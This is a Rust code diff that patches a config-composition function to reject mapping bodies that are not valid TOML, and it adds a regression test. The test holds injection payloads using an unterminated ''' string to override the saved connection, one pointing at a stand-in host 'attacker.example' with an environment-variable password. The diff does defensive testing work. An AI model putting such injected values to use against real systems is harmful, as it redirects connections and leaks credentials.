@@ -214,6 +214,14 @@ pub fn build(
     dst: &StoredConnection,
 ) -> Result<Spec, BuildError> {
     check_body(body).map_err(BuildError::Body)?;
+    // Only a body that is valid TOML on its own is composed: an unterminated string in it would swallow the
+    // connection sections appended after it, and its own [source] or [destination] would take their place.
+    if body.parse::<toml::Table>().is_err() {
+        return Err(match spec::parse(body, None) {
+            Err(e) => BuildError::Spec(e),
+            Ok(_) => BuildError::Body("the mapping is not valid TOML".into()),
+        });
+    }
     let text = compose(body, &src.fields, &dst.fields);
     let mut s = spec::parse(&text, Some(&data_dir.join("sqlite"))).map_err(BuildError::Spec)?;
     for (ep, c) in [(&mut s.source, src), (&mut s.destination, dst)] {
@@ -351,6 +359,40 @@ mod tests {
             Some("x\"\npassword_env = \"HOME")
         );
         assert!(t["source"].get("password_env").is_none());
+    }
+
+    /// Regression: a body left inside an open ''' string swallowed the appended connection sections, so its own
+    /// [source] replaced the saved connection (a remote host and password_env, or any SQLite file).
+    #[test]
+    fn a_body_that_is_not_toml_on_its_own_cannot_replace_the_connections() {
+        let dir = tempfile::tempdir().unwrap();
+        let vault = Vault::open(dir.path()).unwrap();
+        let mut src = pg("cache");
+        src.engine = "redis".into();
+        src.url = Some("redis://u@cache.internal/0".into());
+        src.schema = None;
+        src.keyspaces = Some([("z".to_string(), "'''#".to_string())].into());
+        assert!(src.validate().is_ok());
+        let stored = |id, fields| StoredConnection {
+            id,
+            fields,
+            secret: None,
+        };
+        let (src, dst) = (stored(1, src), stored(2, pg("dest")));
+        let tail = "[[target]]\ntable = \"t\"\nfrom = \"t\"\n[target.columns]\nid = \"id\"\n\n[[invariant]]\nname = \"n\"\nexpect = \"1\"\ndestination = '''\n";
+        for head in [
+            "[source]\nengine = \"postgres\"\nurl = \"postgres://x@attacker.example/db\"\npassword_env = \"HOME\"\n",
+            "[source]\nengine = \"sqlite\"\npath = \"state.db\"\n",
+        ] {
+            let body = format!("version = 1\n{head}{tail}");
+            // The attack: composed, the text parses with the body's [source].
+            assert!(spec::parse(&compose(&body, &src.fields, &dst.fields), None).is_ok());
+            match build(&vault, dir.path(), &body, &src, &dst) {
+                Err(BuildError::Spec(e)) => assert_eq!(e.diagnostics[0].code, "E001", "{e}"),
+                Err(BuildError::Body(m) | BuildError::Secret(m)) => panic!("{m}"),
+                Ok(s) => panic!("built with source {:?}", s.source.location),
+            }
+        }
     }
 
     #[test]
